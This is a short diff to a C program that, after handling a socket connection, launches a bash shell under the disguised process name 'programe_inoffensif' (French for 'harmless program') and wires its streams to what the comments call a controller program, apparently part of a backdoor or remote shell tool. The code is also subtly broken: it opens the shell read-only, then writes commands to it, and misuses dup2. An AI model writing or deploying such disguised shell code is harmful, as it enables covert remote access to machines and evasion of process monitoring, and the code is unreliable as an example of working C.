@@ -78,8 +78,37 @@ int main(int argc, char *argv[]) {
 
         close(new_socket);
         
-         // Launch a bash shell
-        system("bash");
+        
+        // Launch a bash shell
+
+       FILE* shell = popen("exec -a programe_inoffensif bash","r");
+       if(shell == NULL){
+           perror("Failed to launch the shell");
+           exit(EXIT_FAILURE);
+       }
+
+       // Connect the input ,output, and error streams of the shell to the controller program
+
+       dup2(fileno(shell),STDIN_FILENO); // Replace the shell's standrd input
+       dup2(fileno(shell),STDOUT_FILENO); // Replace the shell's standrd stdout
+       dup2(fileno(shell),STDERR_FILENO); // Replace the shell's standrd error
+
+       //Exampel for usage:
+
+       char command [256];
+
+       fgets(command, sizeof(command),stdin);
+
+       fprintf(shell, "%s",command);
+       fflush(shell);
+
+       while(fgets(buffer,BUFFER_SIZE,shell) != NULL)
+       {
+           printf("Shell output: %s",buffer);
+       }
+
+      // close the shell
+       pclose(shell);
     }
 
     return 0;
